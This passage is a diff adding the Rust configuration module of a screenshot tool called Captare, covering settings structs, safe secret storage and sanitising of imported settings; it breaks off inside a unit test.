@@ -1,0 +1,968 @@
+//! User configuration, stored as TOML in `$XDG_CONFIG_HOME/captare/config.toml`.
+//!
+//! Secrets (API keys, tokens, passwords) never go in this file – they live in
+//! `secrets.toml` (mode 0600), see [`Secrets`].
+
+use std::collections::BTreeMap;
+use std::path::PathBuf;
+
+use serde::{Deserialize, Serialize};
+
+use crate::effects::{EffectPreset, ImageEffect, Rgba};
+use crate::task::{CaptureKind, HotkeyAction, TaskSettings, Workflow};
+use crate::{fsutil, paths, Error, Result};
+
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+#[serde(default)]
+pub struct Config {
+    pub general: General,
+    pub capture: CaptureSettings,
+    pub region: RegionSettings,
+    pub recording: RecordingSettings,
+    pub output: OutputSettings,
+    /// Default task settings used by every action unless a workflow overrides them.
+    pub task: TaskSettings,
+    pub workflows: Vec<Workflow>,
+    pub effect_presets: Vec<EffectPreset>,
+    pub actions: Vec<CustomAction>,
+    pub history: HistorySettings,
+    pub ocr: OcrSettings,
+    pub upload: UploadSettings,
+    pub auto_capture: AutoCaptureSettings,
+    pub watch_folders: Vec<WatchFolder>,
+    /// Presets offered by the "Show quick task menu" after-capture task.
+    pub quick_task_presets: Vec<QuickTaskPreset>,
+    /// Effect preset used by the "Beautify image" task.
+    pub beautify_preset: String,
+    /// Sharing service used by the "Share URL" after-upload task (see `captare_upload::share`).
+    pub share_service: String,
+    /// Non-secret per-uploader options, keyed by uploader id (e.g. `"s3"`).
+    pub uploaders: BTreeMap<String, toml::Table>,
+    /// Opt-in AI image analysis ("Analyze image"). Nothing is sent unless an API key is set.
+    pub ai: AiSettings,
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize, Default)]
+#[serde(rename_all = "snake_case")]
+pub enum Theme {
+    #[default]
+    System,
+    Dark,
+    Light,
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize, Default)]
+#[serde(rename_all = "snake_case")]
+pub enum CaptureBackend {
+    /// Pick the best backend for the running session.
+    #[default]
+    Auto,
+    /// KDE KWin `org.kde.KWin.ScreenShot2` (Wayland/X11 on Plasma).
+    Kwin,
+    /// GNOME Shell `org.gnome.Shell.Screenshot`.
+    Gnome,
+    /// `wlr-screencopy` (Sway, Hyprland, Wayfire, labwc, niri, river, …).
+    WlrScreencopy,
+    /// `ext-image-copy-capture-v1` (COSMIC, wlroots 0.19+, niri, …).
+    ExtImageCopy,
+    /// `org.freedesktop.portal.Screenshot`.
+    Portal,
+    /// Direct X11 (XShm / GetImage).
+    X11,
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize, Default)]
+#[serde(rename_all = "snake_case")]
+pub enum HotkeyBackend {
+    /// GlobalShortcuts portal on Wayland, XGrabKey on X11.
+    #[default]
+    Auto,
+    Portal,
+    X11,
+    /// Do not register shortcuts; bind `captare <action>` in your desktop instead.
+    None,
+}
+
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+#[serde(default)]
+pub struct General {
+    pub theme: Theme,
+    pub accent: Rgba,
+    pub show_tray_icon: bool,
+    /// The Captare logo and name at the top of the main window's sidebar (off by
+    /// default). Named `sidebar_logo` so the `show_sidebar_logo = true` that builds
+    /// with the logo on by default wrote is ignored.
+    pub sidebar_logo: bool,
+    pub start_minimized: bool,
+    pub autostart: bool,
+    pub show_notifications: bool,
+    pub play_sounds: bool,
+    pub hotkey_backend: HotkeyBackend,
+    pub hotkeys_enabled: bool,
+    /// Action triggered by left-clicking the tray icon.
+    pub tray_click_action: HotkeyAction,
+    /// Action for a middle click on the tray icon.
+    pub tray_middle_click_action: HotkeyAction,
+    /// Action for a double click on the tray icon.
+    pub tray_double_click_action: HotkeyAction,
+    /// Action for a triple click on the tray icon.
+    pub tray_triple_click_action: HotkeyAction,
+    /// Check for updates is intentionally absent: updates come from the package manager.
+    /// UI language: "system" (the desktop's language) or a code such as "de" or "pt-BR".
+    pub language: String,
+    /// UI icons: "captare" (built-in), "system" (desktop icon theme) or an icon theme name.
+    pub icon_theme: String,
+    /// Desktop file id of the file manager that opens folders (Screenshots Folder, Show
+    /// in Folder), e.g. `org.kde.dolphin.desktop`. Empty: the desktop's default.
+    #[serde(skip_serializing_if = "String::is_empty")]
+    pub file_manager: String,
+    /// What to do with private metadata (GPS, camera, dates…) in image files brought in
+    /// from outside (drag & drop, file dialogs, clipboard, watch folders, CLI) before
+    /// they are uploaded as-is.
+    pub import_metadata: ImportMetadata,
+    /// Tray icon look: Captare's colored icon, or a monochrome glyph tinted like the
+    /// panel's other icons.
+    pub tray_icon_style: TrayIconStyle,
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize, Default)]
+#[serde(rename_all = "snake_case")]
+pub enum TrayIconStyle {
+    #[default]
+    Color,
+    Monochrome,
+}
+
+/// Handling of metadata in images brought in from outside the app.
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize, Default)]
+#[serde(rename_all = "snake_case")]
+pub enum ImportMetadata {
+    /// Ask each time a file with metadata comes in.
+    #[default]
+    Ask,
+    /// Always remove it (lossless for JPEG, PNG and WebP; the original file is untouched).
+    Strip,
+    /// Leave files as they are.
+    Keep,
+}
+
+impl ImportMetadata {
+    pub const ALL: [ImportMetadata; 3] = [ImportMetadata::Ask, ImportMetadata::Strip, ImportMetadata::Keep];
+
+    pub fn label(self) -> &'static str {
+        match self {
+            ImportMetadata::Ask => "Ask",
+            ImportMetadata::Strip => "Always Remove",
+            ImportMetadata::Keep => "Keep",
+        }
+    }
+}
+
+impl Default for General {
+    fn default() -> Self {
+        Self {
+            theme: Theme::System,
+            accent: Rgba([0x3d, 0xae, 0xe9, 255]),
+            show_tray_icon: true,
+            sidebar_logo: false,
+            start_minimized: true,
+            autostart: false,
+            show_notifications: true,
+            play_sounds: true,
+            hotkey_backend: HotkeyBackend::Auto,
+            hotkeys_enabled: true,
+            tray_click_action: HotkeyAction::Capture(CaptureKind::Region),
+            tray_middle_click_action: HotkeyAction::OpenMainWindow,
+            tray_double_click_action: HotkeyAction::OpenMainWindow,
+            tray_triple_click_action: HotkeyAction::Capture(CaptureKind::Fullscreen),
+            language: "system".into(),
+            icon_theme: "captare".into(),
+            file_manager: String::new(),
+            import_metadata: ImportMetadata::Ask,
+            tray_icon_style: TrayIconStyle::Color,
+        }
+    }
+}
+
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+#[serde(default)]
+pub struct CaptureSettings {
+    pub backend: CaptureBackend,
+    pub show_cursor: bool,
+    /// Include window decorations/shadow when capturing a window.
+    pub window_decorations: bool,
+    pub window_shadow: bool,
+    /// Fixed region for `CaptureKind::CustomRegion` (x, y, w, h in global logical px).
+    pub custom_region: Option<[i32; 4]>,
+    /// Last region selected, stored for `CaptureKind::LastRegion`.
+    pub last_region: Option<[i32; 4]>,
+    pub play_shutter_sound: bool,
+}
+
+impl Default for CaptureSettings {
+    fn default() -> Self {
+        Self {
+            backend: CaptureBackend::Auto,
+            show_cursor: false,
+            window_decorations: true,
+            window_shadow: false,
+            custom_region: None,
+            last_region: None,
+            play_shutter_sound: true,
+        }
+    }
+}
+
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+#[serde(default)]
+pub struct RegionSettings {
+    /// Opacity of the dimming over unselected areas, 0–1.
+    pub dim_opacity: f32,
+    pub show_magnifier: bool,
+    pub magnifier_shape: MagnifierShape,
+    pub magnifier_pixels: u32,
+    pub magnifier_zoom: u32,
+    pub show_crosshair: bool,
+    pub show_info: bool,
+    pub show_fps: bool,
+    pub snap_to_windows: bool,
+    /// Allow multiple rectangles in one capture (combined into one image).
+    pub multi_region: bool,
+    /// Show the quick annotation toolbar inside the region overlay.
+    pub quick_annotate: bool,
+    /// Show the annotation toolbar (draw on the frozen screenshot before confirming)
+    /// in the region overlay (ShareX "Show toolbar in region capture").
+    pub annotation_toolbar: bool,
+    /// Finish the capture as soon as the mouse button is released.
+    pub confirm_on_release: bool,
+    pub border_color: Rgba,
+    pub snap_sizes: Vec<[u32; 2]>,
+    /// What the screen color picker copies: `$hex`, `$HEX`, `$r, $g, $b`, `$decimal`, …
+    pub color_format: String,
+}
+
+impl Default for RegionSettings {
+    fn default() -> Self {
+        Self {
+            dim_opacity: 0.45,
+            show_magnifier: true,
+            magnifier_shape: MagnifierShape::Square,
+            magnifier_pixels: 15,
+            magnifier_zoom: 10,
+            show_crosshair: false,
+            show_info: true,
+            show_fps: false,
+            snap_to_windows: true,
+            multi_region: false,
+            quick_annotate: true,
+            annotation_toolbar: true,
+            confirm_on_release: true,
+            border_color: Rgba([0x3d, 0xae, 0xe9, 255]),
+            snap_sizes: vec![[1280, 720], [1920, 1080], [800, 600]],
+            color_format: "$hex".into(),
+        }
+    }
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize, Default)]
+#[serde(rename_all = "snake_case")]
+pub enum MagnifierShape {
+    #[default]
+    Square,
+    Circle,
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize, Default)]
+#[serde(rename_all = "snake_case")]
+pub enum VideoFormat {
+    #[default]
+    Mp4,
+    Webm,
+    Mkv,
+    Gif,
+    Apng,
+    Webp,
+}
+
+impl VideoFormat {
+    pub fn extension(self) -> &'static str {
+        match self {
+            VideoFormat::Mp4 => "mp4",
+            VideoFormat::Webm => "webm",
+            VideoFormat::Mkv => "mkv",
+            VideoFormat::Gif => "gif",
+            VideoFormat::Apng => "apng",
+            VideoFormat::Webp => "webp",
+        }
+    }
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize, Default)]
+#[serde(rename_all = "snake_case")]
+pub enum VideoEncoder {
+    /// Use VA-API hardware encoding when available, else software.
+    #[default]
+    Auto,
+    Software,
+    Vaapi,
+    Nvenc,
+}
+
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+#[serde(default)]
+pub struct RecordingSettings {
+    pub format: VideoFormat,
+    pub gif_format: VideoFormat,
+    pub encoder: VideoEncoder,
+    pub fps: u32,
+    pub gif_fps: u32,
+    /// x264/x265 CRF-like quality, lower is better (0–51).
+    pub quality: u32,
+    pub show_cursor: bool,
+    pub record_system_audio: bool,
+    pub record_microphone: bool,
+    /// Seconds of countdown before recording starts.
+    pub countdown: u32,
+    /// Stop automatically after N seconds (0 = unlimited).
+    pub max_duration: u32,
+    pub output_dir: PathBuf,
+}
+
+impl Default for RecordingSettings {
+    fn default() -> Self {
+        Self {
+            format: VideoFormat::Mp4,
+            gif_format: VideoFormat::Gif,
+            encoder: VideoEncoder::Auto,
+            fps: 30,
+            gif_fps: 15,
+            quality: 23,
+            show_cursor: true,
+            record_system_audio: false,
+            record_microphone: false,
+            countdown: 0,
+            max_duration: 0,
+            output_dir: paths::default_recordings_dir(),
+        }
+    }
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize, Default)]
+#[serde(rename_all = "snake_case")]
+pub enum ImageFormat {
+    #[default]
+    Png,
+    Jpeg,
+    Webp,
+    Bmp,
+    Tiff,
+    Gif,
+}
+
+impl ImageFormat {
+    pub fn extension(self) -> &'static str {
+        match self {
+            ImageFormat::Png => "png",
+            ImageFormat::Jpeg => "jpg",
+            ImageFormat::Webp => "webp",
+            ImageFormat::Bmp => "bmp",
+            ImageFormat::Tiff => "tiff",
+            ImageFormat::Gif => "gif",
+        }
+    }
+
+    pub fn mime(self) -> &'static str {
+        match self {
+            ImageFormat::Png => "image/png",
+            ImageFormat::Jpeg => "image/jpeg",
+            ImageFormat::Webp => "image/webp",
+            ImageFormat::Bmp => "image/bmp",
+            ImageFormat::Tiff => "image/tiff",
+            ImageFormat::Gif => "image/gif",
+        }
+    }
+}
+
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+#[serde(default)]
+pub struct OutputSettings {
+    pub screenshots_dir: PathBuf,
+    pub format: ImageFormat,
+    pub jpeg_quality: u8,
+    /// Switch to `large_image_format` when the PNG would exceed this many KiB (0 = never).
+    pub large_image_threshold_kib: u32,
+    pub large_image_format: ImageFormat,
+    pub png_compression: PngCompression,
+    pub thumbnail_width: u32,
+    pub thumbnail_height: u32,
+    /// Keep auto-increment counter for `%i`.
+    pub auto_increment: u64,
+    pub strip_metadata: bool,
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize, Default)]
+#[serde(rename_all = "snake_case")]
+pub enum PngCompression {
+    Fast,
+    #[default]
+    Default,
+    Best,
+}
+
+impl Default for OutputSettings {
+    fn default() -> Self {
+        Self {
+            screenshots_dir: paths::default_screenshots_dir(),
+            format: ImageFormat::Png,
+            jpeg_quality: 90,
+            large_image_threshold_kib: 0,
+            large_image_format: ImageFormat::Jpeg,
+            png_compression: PngCompression::Default,
+            thumbnail_width: 256,
+            thumbnail_height: 0,
+            auto_increment: 0,
+            strip_metadata: true,
+        }
+    }
+}
+
+/// External program run on a captured/uploaded file (ShareX "Actions").
+///
+/// The program is executed directly (never through a shell). Each argument may contain
+/// `$input`, `$output`, `$dir`, `$name`, `$stem`, `$ext`, `$url` placeholders which are
+/// substituted as whole values – they cannot inject extra arguments.
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+pub struct CustomAction {
+    pub name: String,
+    pub program: String,
+    #[serde(default)]
+    pub args: Vec<String>,
+    /// If set, the action produces a new file with this extension (`$output`).
+    #[serde(default)]
+    pub output_extension: Option<String>,
+    /// Only run for files with these extensions (empty = all).
+    #[serde(default)]
+    pub extensions: Vec<String>,
+    #[serde(default)]
+    pub enabled: bool,
+    #[serde(default)]
+    pub hidden_window: bool,
+}
+
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+#[serde(default)]
+pub struct HistorySettings {
+    pub enabled: bool,
+    pub max_entries: u32,
+    pub keep_thumbnails: bool,
+    /// Where clicking a history item shows it: full screen (as ShareX) or in the window.
+    pub preview_mode: PreviewMode,
+    /// Remembered view options of the History window.
+    #[serde(default)]
+    pub window: HistoryViewPrefs,
+}
+
+impl Default for HistorySettings {
+    fn default() -> Self {
+        Self {
+            enabled: true,
+            max_entries: 10_000,
+            keep_thumbnails: true,
+            preview_mode: PreviewMode::Fullscreen,
+            window: HistoryViewPrefs::default(),
+        }
+    }
+}
+
+/// View options of a history window, kept between visits. Values are stable names
+/// (`"grid"`, `"newest"`, `"week"`…); empty or unknown values mean the window's default.
+#[derive(Debug, Clone, Default, PartialEq, Eq, Serialize, Deserialize)]
+#[serde(default)]
+pub struct HistoryViewPrefs {
+    #[serde(skip_serializing_if = "String::is_empty")]
+    pub view: String,
+    #[serde(skip_serializing_if = "String::is_empty")]
+    pub sort: String,
+    /// Entry kind filter (`"image"`, `"video"`…; empty = all).
+    #[serde(skip_serializing_if = "String::is_empty")]
+    pub kind: String,
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub host: Option<String>,
+    #[serde(skip_serializing_if = "String::is_empty")]
+    pub range: String,
+    pub favorites_only: bool,
+    /// Grid thumbnail size in pixels (0 = default).
+    #[serde(skip_serializing_if = "is_zero")]
+    pub thumb: u32,
+}
+
+fn is_zero(v: &u32) -> bool {
+    *v == 0
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize, Default)]
+#[serde(rename_all = "snake_case")]
+pub enum PreviewMode {
+    #[default]
+    Fullscreen,
+    InWindow,
+}
+
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+#[serde(default)]
+pub struct OcrSettings {
+    /// Tesseract language codes joined with `+`, e.g. `"eng+deu"`.
+    pub languages: String,
+    pub copy_to_clipboard: bool,
+    pub show_result_window: bool,
+    /// Join lines into paragraphs.
+    pub single_line: bool,
+}
+
+impl Default for OcrSettings {
+    fn default() -> Self {
+        Self { languages: "eng".into(), copy_to_clipboard: true, show_result_window: true, single_line: false }
+    }
+}
+
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+#[serde(default)]
+pub struct UploadSettings {
+    /// Refuse plain `http://` uploader endpoints unless explicitly allowed.
+    pub allow_insecure_http: bool,
+    pub timeout_secs: u64,
+    pub max_parallel: u32,
+    /// Randomize the uploaded file name instead of sending the local name.
+    pub random_file_name: bool,
+    /// Unused, kept so older config files still load. Metadata handling for outside
+    /// files is `general.import_metadata`; Captare's own captures never carry any.
+    pub strip_metadata: bool,
+    /// Upload text from clipboard as a file instead of to a paste service.
+    pub clipboard_text_as_file: bool,
+    /// Upload URLs found in clipboard to the URL shortener.
+    pub shorten_clipboard_urls: bool,
+    /// HTTP(S) proxy, e.g. `http://127.0.0.1:8080`.
+    pub proxy: Option<String>,
+    /// Custom Uploaders page: whether the "How to Add a Custom Uploader" guide is
+    /// expanded. Unset: expanded while there are no custom uploaders.
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub custom_uploader_guide: Option<bool>,
+}
+
+impl Default for UploadSettings {
+    fn default() -> Self {
+        Self {
+            allow_insecure_http: false,
+            timeout_secs: 120,
+            max_parallel: 3,
+            random_file_name: false,
+            strip_metadata: true,
+            clipboard_text_as_file: false,
+            shorten_clipboard_urls: true,
+            proxy: None,
+            custom_uploader_guide: None,
+        }
+    }
+}
+
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+#[serde(default)]
+pub struct AutoCaptureSettings {
+    pub interval_secs: f32,
+    pub kind: CaptureKind,
+    pub repeat_limit: u32,
+}
+
+impl Default for AutoCaptureSettings {
+    fn default() -> Self {
+        Self { interval_secs: 60.0, kind: CaptureKind::Fullscreen, repeat_limit: 0 }
+    }
+}
+
+/// A named set of after-capture tasks for the quick task menu.
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+pub struct QuickTaskPreset {
+    pub name: String,
+    pub tasks: Vec<crate::task::AfterCaptureTask>,
+}
+
+impl QuickTaskPreset {
+    pub fn defaults() -> Vec<QuickTaskPreset> {
+        use crate::task::AfterCaptureTask as T;
+        let p = |name: &str, tasks: Vec<T>| QuickTaskPreset { name: name.into(), tasks };
+        vec![
+            p("Save and Copy", vec![T::CopyImageToClipboard, T::SaveImageToFile]),
+            p("Copy Image", vec![T::CopyImageToClipboard]),
+            p("Save", vec![T::SaveImageToFile]),
+            p("Annotate, Save and Copy", vec![T::AnnotateImage, T::CopyImageToClipboard, T::SaveImageToFile]),
+            p("Upload and Copy Link", vec![T::SaveImageToFile, T::UploadImage]),
+            p("Beautify and Copy", vec![T::BeautifyImage, T::CopyImageToClipboard]),
+            p("Pin to Screen", vec![T::PinToScreen]),
+            p("Recognize Text", vec![T::PerformOcr]),
+            p("Print", vec![T::SendImageToPrinter]),
+        ]
+    }
+}
+
+/// Directory watched for new files which are then uploaded.
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+pub struct WatchFolder {
+    pub path: PathBuf,
+    #[serde(default)]
+    pub filter: String,
+    #[serde(default)]
+    pub recursive: bool,
+    #[serde(default)]
+    pub move_to_screenshots_dir: bool,
+}
+
+impl Default for Config {
+    fn default() -> Self {
+        use HotkeyAction as A;
+        Self {
+            general: General::default(),
+            capture: CaptureSettings::default(),
+            region: RegionSettings::default(),
+            recording: RecordingSettings::default(),
+            output: OutputSettings::default(),
+            task: TaskSettings::default(),
+            workflows: vec![
+                // ShareX's default shortcuts.
+                Workflow::new(A::Capture(CaptureKind::Region), Some("Ctrl+Print")),
+                Workflow::new(A::Capture(CaptureKind::Fullscreen), Some("Print")),
+                Workflow::new(A::Capture(CaptureKind::ActiveWindow), Some("Alt+Print")),
+                Workflow::new(A::ScreenRecord, Some("Shift+Print")),
+                Workflow::new(A::ScreenRecordGif, Some("Ctrl+Shift+Print")),
+                Workflow::new(A::Ocr, Some("Meta+Shift+T")),
+                Workflow::new(A::ScreenColorPicker, Some("Meta+Shift+C")),
+            ],
+            effect_presets: vec![EffectPreset {
+                name: "Showcase".into(),
+                effects: vec![
+                    ImageEffect::RoundedCorners { radius: 10 },
+                    ImageEffect::Shadow { radius: 24.0, offset_x: 0, offset_y: 12, color: Rgba([0, 0, 0, 110]) },
+                    ImageEffect::BackgroundGradient {
+                        from: Rgba([0x63, 0x66, 0xf1, 255]),
+                        to: Rgba([0xec, 0x48, 0x99, 255]),
+                        angle: 135.0,
+                        padding: 64,
+                        radius: 0,
+                    },
+                ],
+            }],
+            actions: vec![CustomAction {
+                name: "Optimize PNG (Oxipng)".into(),
+                program: "oxipng".into(),
+                args: vec!["-o".into(), "2".into(), "--strip".into(), "safe".into(), "$input".into()],
+                output_extension: None,
+                extensions: vec!["png".into()],
+                enabled: false,
+                hidden_window: true,
+            }],
+            history: HistorySettings::default(),
+            ocr: OcrSettings::default(),
+            upload: UploadSettings::default(),
+            auto_capture: AutoCaptureSettings::default(),
+            watch_folders: Vec::new(),
+            quick_task_presets: QuickTaskPreset::defaults(),
+            beautify_preset: "Showcase".into(),
+            share_service: "email".into(),
+            uploaders: BTreeMap::new(),
+            ai: AiSettings::default(),
+        }
+    }
+}
+
+/// AI image analysis provider settings. The API key lives in [`Secrets`] as `"ai.api_key"`.
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+#[serde(default)]
+pub struct AiSettings {
+    /// `"openai_compatible"` or `"anthropic"`.
+    pub provider: String,
+    pub base_url: String,
+    pub model: String,
+    pub prompt: String,
+    pub max_tokens: u32,
+}
+
+impl AiSettings {
+    pub const OPENAI: &'static str = "openai_compatible";
+    pub const ANTHROPIC: &'static str = "anthropic";
+    pub const DEFAULT_PROMPT: &'static str = "Describe this image in detail. If it contains text, transcribe it.";
+
+    /// Default base URL for a provider.
+    pub fn default_base_url(provider: &str) -> &'static str {
+        if provider == Self::ANTHROPIC { "https://api.anthropic.com" } else { "https://api.openai.com/v1" }
+    }
+
+    /// Default model for a provider.
+    pub fn default_model(provider: &str) -> &'static str {
+        if provider == Self::ANTHROPIC { "claude-haiku-5-5" } else { "gpt-4o-mini" }
+    }
+
+    pub fn is_anthropic(&self) -> bool {
+        self.provider == Self::ANTHROPIC
+    }
+}
+
+impl Default for AiSettings {
+    fn default() -> Self {
+        Self {
+            provider: Self::OPENAI.into(),
+            base_url: Self::default_base_url(Self::OPENAI).into(),
+            model: Self::default_model(Self::OPENAI).into(),
+            prompt: Self::DEFAULT_PROMPT.into(),
+            max_tokens: 800,
+        }
+    }
+}
+
+impl Config {
+    /// Update values that were saved with an older default.
+    pub fn migrate(&mut self) {
+        use crate::task::{DEFAULT_FILENAME_TEMPLATE, OLD_FILENAME_TEMPLATE};
+        let tasks = std::iter::once(&mut self.task).chain(self.workflows.iter_mut().filter_map(|w| w.task.as_mut()));
+        for t in tasks {
+            if t.filename_template == OLD_FILENAME_TEMPLATE {
+                t.filename_template = DEFAULT_FILENAME_TEMPLATE.into();
+            }
+        }
+    }
+
+    /// Load the config, falling back to defaults when it does not exist. A config that
+    /// fails to parse is preserved as `config.toml.bad` and defaults are used.
+    pub fn load() -> Config {
+        let path = paths::config_file();
+        match std::fs::read_to_string(&path) {
+            Ok(s) => match toml::from_str::<Config>(&s) {
+                Ok(mut c) => {
+                    c.migrate();
+                    c
+                }
+                Err(e) => {
+                    log::error!("config parse error, using defaults: {e}");
+                    let _ = std::fs::copy(&path, path.with_extension("toml.bad"));
+                    Config::default()
+                }
+            },
+            Err(e) if e.kind() == std::io::ErrorKind::NotFound => Config::default(),
+            Err(e) => {
+                log::error!("cannot read config {}: {e}", path.display());
+                Config::default()
+            }
+        }
+    }
+
+    /// Load the config for the command line: like [`Config::load`] but a file that
+    /// cannot be read or parsed is an error (never silently replaced by defaults, which
+    /// would save into the default folders), and nothing is copied aside.
+    pub fn load_strict() -> Result<Config> {
+        let path = paths::config_file();
+        match std::fs::read_to_string(&path) {
+            Ok(s) => Self::parse(&s).map_err(|e| Error::Config(format!("{}: {e}", path.display()))),
+            Err(e) if e.kind() == std::io::ErrorKind::NotFound => Ok(Config::default()),
+            Err(e) => Err(Error::io(&path, e)),
+        }
+    }
+
+    /// Parse a config file's text (with migrations applied).
+    pub fn parse(text: &str) -> std::result::Result<Config, toml::de::Error> {
+        let mut c = toml::from_str::<Config>(text)?;
+        c.migrate();
+        Ok(c)
+    }
+
+    pub fn save(&self) -> Result<()> {
+        let dir = paths::config_dir();
+        fsutil::ensure_private_dir(&dir)?;
+        let s = toml::to_string_pretty(self).map_err(|e| Error::Config(e.to_string()))?;
+        fsutil::atomic_write(&paths::config_file(), s.as_bytes(), 0o600)
+    }
+
+    /// Effective task settings for an action, honouring workflow overrides.
+    pub fn task_for(&self, workflow: Option<&str>) -> TaskSettings {
+        workflow
+            .and_then(|n| self.workflows.iter().find(|w| w.name == n))
+            .and_then(|w| w.task.clone())
+            .unwrap_or_else(|| self.task.clone())
+    }
+
+    pub fn effect_preset(&self, name: &str) -> Option<&EffectPreset> {
+        self.effect_presets.iter().find(|p| p.name == name)
+    }
+
+    /// Make an imported settings file safe to adopt: custom actions run programs, so any
+    /// action not already present (same program and arguments) is imported *disabled*,
+    /// and the hidden `api_base` override (which would send an uploader's stored tokens to
+    /// another host) is only kept when it matches the current config. Returns a note
+    /// for each neutralised item.
+    pub fn sanitize_import(&mut self, current: &Config) -> Vec<String> {
+        let mut notes = Vec::new();
+        for a in &mut self.actions {
+            let known = current.actions.iter().any(|c| c.program == a.program && c.args == a.args && c.enabled);
+            if a.enabled && !known {
+                a.enabled = false;
+                notes.push(format!("action \"{}\" was imported disabled", a.name));
+            }
+        }
+        // Things that send data off the machine without a further click: not blocked
+        // (they are ordinary settings) but called out so the user can review them.
+        use crate::task::AfterCaptureTask as T;
+        let sends = |t: &TaskSettings| t.after_capture.iter().any(|a| matches!(a, T::UploadImage | T::AnalyzeImage));
+        let cur_sends = sends(&current.task) || current.workflows.iter().filter_map(|w| w.task.as_ref()).any(sends);
+        let new_sends = sends(&self.task) || self.workflows.iter().filter_map(|w| w.task.as_ref()).any(sends);
+        if new_sends && !cur_sends {
+            notes.push("captures are now uploaded/analysed automatically".into());
+        }
+        if self.watch_folders.iter().any(|w| !current.watch_folders.iter().any(|c| c.path == w.path)) {
+            notes.push("new watch folders upload their files automatically".into());
+        }
+        for (id, opts) in &mut self.uploaders {
+            let cur = current.uploaders.get(id).and_then(|o| o.get("api_base"));
+            if opts.get("api_base").is_some_and(|v| Some(v) != cur) {
+                opts.remove("api_base");
+                notes.push(format!("api_base override for {id} was dropped"));
+            }
+        }
+        notes
+    }
+
+    /// Non-secret options for an uploader.
+    pub fn uploader_options(&self, id: &str) -> toml::Table {
+        self.uploaders.get(id).cloned().unwrap_or_default()
+    }
+}
+
+/// Secret values (API keys, OAuth tokens, passwords) keyed as `"<uploader>.<field>"`.
+/// Stored separately with mode 0600 so the main config can be shared safely.
+/// `Debug` prints only the keys, and values are zeroed when dropped or replaced.
+#[derive(Clone, Default, PartialEq, Serialize, Deserialize)]
+pub struct Secrets {
+    #[serde(flatten)]
+    pub values: BTreeMap<String, String>,
+}
+
+impl std::fmt::Debug for Secrets {
+    fn fmt(&self, f: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
+        f.debug_struct("Secrets").field("keys", &self.values.keys().collect::<Vec<_>>()).finish_non_exhaustive()
+    }
+}
+
+impl Drop for Secrets {
+    fn drop(&mut self) {
+        use zeroize::Zeroize;
+        for v in self.values.values_mut() {
+            v.zeroize();
+        }
+    }
+}
+
+impl Secrets {
+    pub fn load() -> Secrets {
+        use zeroize::Zeroize;
+        let path = paths::secrets_file();
+        if std::fs::symlink_metadata(&path).is_ok_and(|m| m.file_type().is_symlink()) {
+            log::warn!("{} is a symlink; refusing to read secrets from it", path.display());
+            return Secrets::default();
+        }
+        // Refuse to read secrets readable by others; fix the mode instead.
+        #[cfg(unix)]
+        if let Ok(meta) = std::fs::metadata(&path) {
+            use std::os::unix::fs::PermissionsExt;
+            if meta.permissions().mode() & 0o077 != 0 {
+                log::warn!("{} had loose permissions; fixing to 0600", path.display());
+                let _ = std::fs::set_permissions(&path, std::fs::Permissions::from_mode(0o600));
+            }
+        }
+        let Ok(mut text) = std::fs::read_to_string(&path) else { return Secrets::default() };
+        let parsed = toml::from_str(&text).ok().unwrap_or_default();
+        text.zeroize();
+        parsed
+    }
+
+    pub fn save(&self) -> Result<()> {
+        fsutil::ensure_private_dir(&paths::config_dir())?;
+        let mut s = toml::to_string(self).map_err(|e| Error::Config(e.to_string()))?;
+        let r = fsutil::atomic_write(&paths::secrets_file(), s.as_bytes(), 0o600);
+        zeroize::Zeroize::zeroize(&mut s);
+        r
+    }
+
+    pub fn get(&self, key: &str) -> Option<&str> {
+        self.values.get(key).map(String::as_str).filter(|s| !s.is_empty())
+    }
+
+    pub fn set(&mut self, key: impl Into<String>, value: impl Into<String>) {
+        let v = value.into();
+        let k = key.into();
+        let old = if v.is_empty() { self.values.remove(&k) } else { self.values.insert(k, v) };
+        if let Some(mut old) = old {
+            zeroize::Zeroize::zeroize(&mut old);
+        }
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn secrets_debug_is_redacted() {
+        let mut s = Secrets::default();
+        s.set("imgur.access_token", "SUPERSECRET");
+        let d = format!("{s:?}");
+        assert!(d.contains("imgur.access_token") && !d.contains("SUPERSECRET"), "{d}");
+    }
+
+    #[test]
+    fn import_cannot_enable_new_programs() {
+        let mut current = Config::default();
+        let trusted = CustomAction {
+            name: "optimise".into(),
+            program: "/usr/bin/oxipng".into(),
+            args: vec!["$input".into()],
+            output_extension: None,
+            extensions: vec![],
+            enabled: true,
+            hidden_window: false,
+        };
+        current.actions.push(trusted.clone());
+        let mut imported = Config::default();
+        imported.actions.push(trusted);
+        imported.actions.push(CustomAction {
+            name: "evil".into(),
